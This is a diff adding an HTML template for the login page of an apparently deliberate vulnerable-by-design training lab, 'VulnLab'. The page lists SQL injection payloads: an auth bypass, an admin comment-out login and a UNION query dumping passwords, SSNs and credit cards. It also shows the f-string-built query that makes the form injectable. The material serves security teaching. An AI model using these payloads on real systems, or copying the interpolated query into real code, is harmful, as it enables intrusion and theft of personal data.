@@ -1,0 +1,40 @@
+{% extends "vulnerable/base.html" %}
+{% block title %}Login — VulnLab{% endblock %}
+{% block content %}
+<div style="max-width:500px;margin:3rem auto">
+  <div style="text-align:center;margin-bottom:2rem">
+    <div style="color:var(--dim);font-size:.75rem;letter-spacing:.15em;margin-bottom:.5rem">// VULNERABILITY MODULE 01 + 03</div>
+    <h1>AUTHENTICATION</h1>
+    <div style="margin-top:.5rem;display:flex;gap:.5rem;justify-content:center;flex-wrap:wrap">
+      <span class="vuln-badge">SQL INJECTION</span>
+      <span class="vuln-badge">BROKEN AUTH</span>
+    </div>
+  </div>
+  <div class="card">
+    <div class="card-header"><div class="dot dot-red"></div><div class="dot dot-amber"></div><div class="dot dot-green"></div><span class="card-title">login — vulnerable endpoint</span></div>
+    <div class="card-body">
+      {% if error %}<div class="alert alert-red">{{ error }}</div>{% endif %}
+      <form method="POST" action="/login">
+        <div class="form-group"><label>USERNAME</label><input type="text" name="username" placeholder="try: ' OR '1'='1' --" autocomplete="off"></div>
+        <div class="form-group"><label>PASSWORD</label><input type="password" name="password" placeholder="any password"></div>
+        <button type="submit" class="btn btn-green" style="width:100%">LOGIN →</button>
+      </form>
+      <hr>
+      <h3>SQLi Payloads to Try</h3>
+      <div class="code-block red"># Bypass auth entirely
+username: ' OR '1'='1' --
+password: anything
+
+# Login as admin directly  
+username: admin'--
+password: (empty)
+
+# UNION dump via /search
+/search?q=' UNION SELECT id,username,password,email,role,ssn,credit_card FROM users--</div>
+      <h3>Why it's vulnerable</h3>
+      <p>Query built with f-string interpolation:</p>
+      <div class="code-block red">f"SELECT * FROM users WHERE username = '{username}' AND password = '{password}'"</div>
+    </div>
+  </div>
+</div>
+{% endblock %}
